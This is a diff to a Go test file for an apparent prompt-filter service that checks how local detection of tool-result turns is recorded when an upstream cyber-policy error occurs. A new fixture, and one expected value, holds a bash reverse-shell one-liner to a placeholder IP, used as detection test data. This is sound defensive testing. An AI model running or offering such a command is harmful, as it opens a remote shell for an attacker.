@@ -239,17 +239,21 @@ func TestUpstreamCyberPolicyFallbackKeepsToolContextWithoutPrompt(t *testing.T) 
 	}
 }
 
-// A pure tool-result turn is a confirmed local miss only when the synchronous
-// evaluation actually scanned the tool layers. With the balanced profile and
-// inherited layers (tool layers resolve to off) or with the auxiliary shadow
-// layers moved to the async shadow audit, nothing was checked before
-// forwarding, so the comparison stays evidence_unavailable as in 1.0.31. The
-// fingerprint rule is independent of the comparison.
+// A pure tool-result turn is a confirmed local miss when local evaluation
+// inspected the tool layers (either synchronously or by resolving its deferred
+// shadow audit snapshot on upstream CYB). With the balanced profile and
+// inherited layers (tool layers resolve to off), nothing was configured to scan
+// the tool layers, so the comparison stays evidence_unavailable. When a
+// deferred shadow tool layer actually matched a local rule, the upstream CYB
+// incident resolves to local_detected / audit_hit rather than evidence_unavailable.
 func TestUpstreamCyberPolicyToolResultTurnComparisonFollowsSynchronousInspection(t *testing.T) {
 	gin.SetMode(gin.TestMode)
-	body := []byte(`{"model":"gpt-5.5","input":[` +
+	benignBody := []byte(`{"model":"gpt-5.5","input":[` +
 		`{"type":"function_call","call_id":"call_1","name":"shell","arguments":"{\"cmd\":\"cat report.txt\"}"},` +
 		`{"type":"function_call_output","call_id":"call_1","output":"synthetic tool output alpha"}]}`)
+	detectedBody := []byte(`{"model":"gpt-5.5","input":[` +
+		`{"type":"function_call","call_id":"call_1","name":"shell","arguments":"{\"cmd\":\"cat report.txt\"}"},` +
+		`{"type":"function_call_output","call_id":"call_1","output":"bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"}]}`)
 
 	balanced := promptfilter.DefaultConfig()
 	balanced.Enabled = true
@@ -263,27 +267,31 @@ func TestUpstreamCyberPolicyToolResultTurnComparisonFollowsSynchronousInspection
 	asyncShadow = promptfilter.NormalizeConfig(asyncShadow)
 
 	cases := []struct {
-		name string
-		cfg  promptfilter.Config
-		want string
+		name        string
+		cfg         promptfilter.Config
+		body        []byte
+		want        string
+		wantOutcome string
+		wantText    string
 	}{
-		{"balanced_inherit", balanced, database.PromptPolicyComparisonEvidenceUnavailable},
-		{"shadow_async_audit", asyncShadow, database.PromptPolicyComparisonEvidenceUnavailable},
-		{"production_layers", promptGuardV2ProductionLayerConfig(), database.PromptPolicyComparisonConfirmedMiss},
+		{"balanced_inherit", balanced, benignBody, database.PromptPolicyComparisonEvidenceUnavailable, database.PromptPolicyOutcomeNoHit, "synthetic tool output alpha"},
+		{"shadow_async_audit", asyncShadow, benignBody, database.PromptPolicyComparisonConfirmedMiss, database.PromptPolicyOutcomeNoHit, "synthetic tool output alpha"},
+		{"shadow_async_audit_detected", asyncShadow, detectedBody, database.PromptPolicyComparisonLocalDetected, database.PromptPolicyOutcomeAuditHit, "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"},
+		{"production_layers", promptGuardV2ProductionLayerConfig(), benignBody, database.PromptPolicyComparisonConfirmedMiss, database.PromptPolicyOutcomeNoHit, "synthetic tool output alpha"},
 	}
-	wantFingerprint := promptfilter.PromptEvidenceFingerprint(promptPolicyAuxiliaryFingerprintText(promptfilter.RequestEnvelope{Segments: []promptfilter.Segment{
-		{Origin: promptfilter.OriginToolArguments, Text: `{"cmd":"cat report.txt"}`, Trust: promptfilter.SegmentTrustClientSupplied},
-		{Origin: promptfilter.OriginToolOutput, Text: "synthetic tool output alpha", Trust: promptfilter.SegmentTrustClientSupplied},
-	}}))
 	for _, tc := range cases {
 		t.Run(tc.name, func(t *testing.T) {
+			wantFingerprint := promptfilter.PromptEvidenceFingerprint(promptPolicyAuxiliaryFingerprintText(promptfilter.RequestEnvelope{Segments: []promptfilter.Segment{
+				{Origin: promptfilter.OriginToolArguments, Text: `{"cmd":"cat report.txt"}`, Trust: promptfilter.SegmentTrustClientSupplied},
+				{Origin: promptfilter.OriginToolOutput, Text: tc.wantText, Trust: promptfilter.SegmentTrustClientSupplied},
+			}}))
 			handler, db := newPromptPolicyAuxTestHandler(t)
 			handler.store.SetPromptFilterConfig(tc.cfg)
 			ctx, _ := gin.CreateTestContext(httptest.NewRecorder())
 			ctx.Request = httptest.NewRequest(http.MethodPost, "/v1/responses", nil)
 			ctx.Request.Header.Set("X-Request-ID", "tool-turn-"+tc.name)
-			ctx.Set("raw_body", body)
-			if blocked := handler.inspectPromptFilterOpenAI(ctx, body, "/v1/responses", "gpt-5.5"); blocked {
+			ctx.Set("raw_body", tc.body)
+			if blocked := handler.inspectPromptFilterOpenAI(ctx, tc.body, "/v1/responses", "gpt-5.5"); blocked {
 				t.Fatal("synthetic tool-result turn was blocked locally")
 			}
 			incidentID, accepted := handler.logUpstreamCyberPolicy(ctx, "/v1/responses", "gpt-5.5", []byte(`{"error":{"code":"cyber_policy"}}`))
@@ -295,8 +303,8 @@ func TestUpstreamCyberPolicyToolResultTurnComparisonFollowsSynchronousInspection
 			if err != nil {
 				t.Fatalf("GetPromptPolicyIncident: %v", err)
 			}
-			if incident.LocalEvaluationState != database.PromptPolicyEvaluationCompleted || incident.LocalComparison != tc.want {
-				t.Fatalf("comparison = state %q comparison %q, want completed/%s", incident.LocalEvaluationState, incident.LocalComparison, tc.want)
+			if incident.LocalEvaluationState != database.PromptPolicyEvaluationCompleted || incident.LocalComparison != tc.want || incident.LocalOutcome != tc.wantOutcome {
+				t.Fatalf("comparison = state %q comparison %q outcome %q, want completed/%s/%s", incident.LocalEvaluationState, incident.LocalComparison, incident.LocalOutcome, tc.want, tc.wantOutcome)
 			}
 			if incident.PromptAvailable {
 				t.Fatal("tool-result turn reported a current-user prompt")
